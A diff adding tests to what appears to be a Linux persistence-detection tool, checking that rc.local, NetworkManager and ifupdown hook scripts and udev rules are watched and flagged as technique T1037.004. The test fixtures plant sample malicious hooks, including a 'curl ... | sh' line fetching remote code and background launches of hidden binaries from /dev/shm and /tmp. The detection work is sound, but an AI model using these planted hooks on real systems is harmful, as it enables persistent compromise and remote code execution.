@@ -207,6 +207,58 @@ def test_login_message_scripts_are_watched_and_read_as_scripts(tree):
     assert pw.why_not_disabled("init", "/etc/update-motd.d/99-planted") is None
 
 
+EVENT_SCRIPTS = ("/etc/rc.d/rc.local", "/etc/NetworkManager/dispatcher.d/*", "/etc/NetworkManager/dispatcher.d/*/*",
+                 "/etc/network/if-pre-up.d/*", "/etc/network/if-up.d/*", "/etc/network/if-down.d/*",
+                 "/etc/network/if-post-down.d/*", "/usr/local/lib/udev/rules.d/*")
+
+
+def test_scripts_root_runs_at_boot_and_on_network_and_device_events_are_watched(tree):
+    """systemd on Fedora and RHEL runs /etc/rc.d/rc.local at boot, NetworkManager and ifupdown run every script in
+    their hook folders as root when an interface changes, and udev reads rules from /usr/local/lib too: none of
+    them was read."""
+    root, _home, options, manifest = tree
+    put(root / "etc/NetworkManager/dispatcher.d/20-chrony", "#!/bin/sh\nchronyc onoffline >/dev/null 2>&1\n", 0o755)
+    pw.baseline(manifest, **options)
+    put(root / "etc/rc.d/rc.local", "#!/bin/bash\ntouch /var/lock/subsys/local\n/dev/shm/.r/agent &\n", 0o755)
+    put(root / "etc/NetworkManager/dispatcher.d/99-planted", "#!/bin/sh\ncurl -s http://198.51.100.7/n | sh\n", 0o755)
+    put(root / "etc/NetworkManager/dispatcher.d/pre-up.d/10-planted", "#!/bin/sh\n/tmp/.n/run &\n", 0o755)
+    put(root / "etc/NetworkManager/dispatcher.d/20-chrony", "#!/bin/sh\nchronyc onoffline\n/var/tmp/.c &\n", 0o755)
+    put(root / "etc/network/if-up.d/zz-planted", "#!/bin/sh\n/dev/shm/.i/run &\n", 0o755)
+    put(root / "etc/network/if-post-down.d/wireless", "#!/bin/sh\nexit 0\n", 0o755)
+    put(root / "usr/local/lib/udev/rules.d/99-planted.rules", 'ACTION=="add", SUBSYSTEM=="net", RUN+="/tmp/.u/run"\n')
+    found = check(manifest, options)
+    assert set(found) == {
+        ("added", "init", "/etc/rc.d/rc.local"), ("added", "init", "/etc/NetworkManager/dispatcher.d/99-planted"),
+        ("added", "init", "/etc/NetworkManager/dispatcher.d/pre-up.d/10-planted"),
+        ("changed", "init", "/etc/NetworkManager/dispatcher.d/20-chrony"),
+        ("added", "init", "/etc/network/if-up.d/zz-planted"), ("added", "init", "/etc/network/if-post-down.d/wireless"),
+        ("added", "init", "/usr/local/lib/udev/rules.d/99-planted.rules")}
+    assert {item["technique"] for item in found.values()} == {"T1037.004"}
+    assert found[("added", "init", "/etc/network/if-post-down.d/wireless")]["severity"] == "MEDIUM"
+    for change, location in (("added", "/etc/rc.d/rc.local"), ("added", "/etc/NetworkManager/dispatcher.d/99-planted"),
+                             ("added", "/etc/NetworkManager/dispatcher.d/pre-up.d/10-planted"),
+                             ("changed", "/etc/NetworkManager/dispatcher.d/20-chrony"),
+                             ("added", "/etc/network/if-up.d/zz-planted"),
+                             ("added", "/usr/local/lib/udev/rules.d/99-planted.rules")):
+        assert found[(change, "init", location)]["severity"] == "HIGH", location
+    assert pw.why_not_disabled("init", "/etc/rc.d/rc.local") is None
+    assert set(EVENT_SCRIPTS) <= {entry.split(":", 1)[1] for entry in pw.watched_now() if entry.startswith("init:")}
+
+
+def test_a_baseline_from_before_the_event_scripts_were_watched_lists_them_as_newly_watched(tree):
+    root, _home, options, manifest = tree
+    put(root / "etc/NetworkManager/dispatcher.d/20-chrony", "#!/bin/sh\nchronyc onoffline >/dev/null 2>&1\n", 0o755)
+    pw.baseline(manifest, **options)
+    saved = json.loads(manifest.read_text())
+    saved["watched"] = [entry for entry in saved["watched"] if entry.split(":", 1)[1] not in EVENT_SCRIPTS]
+    saved["entries"].pop("init:/etc/NetworkManager/dispatcher.d/20-chrony")
+    manifest.write_text(json.dumps(saved))
+    report = pw.check(manifest, **options)
+    assert report["findings"] == []
+    assert report["newly_watched_entries"] == [
+        dict(category="init", location="/etc/NetworkManager/dispatcher.d/20-chrony", technique="T1037.004")]
+
+
 ZSH_AND_FISH = ("~/.zlogout", "~/.config/fish/conf.d/*", "~/.config/fish/functions/*", "/etc/zshenv", "/etc/zprofile",
                 "/etc/zshrc", "/etc/zlogin", "/etc/zlogout", "/etc/fish/config.fish", "/etc/fish/conf.d/*",
                 "/etc/fish/functions/*")
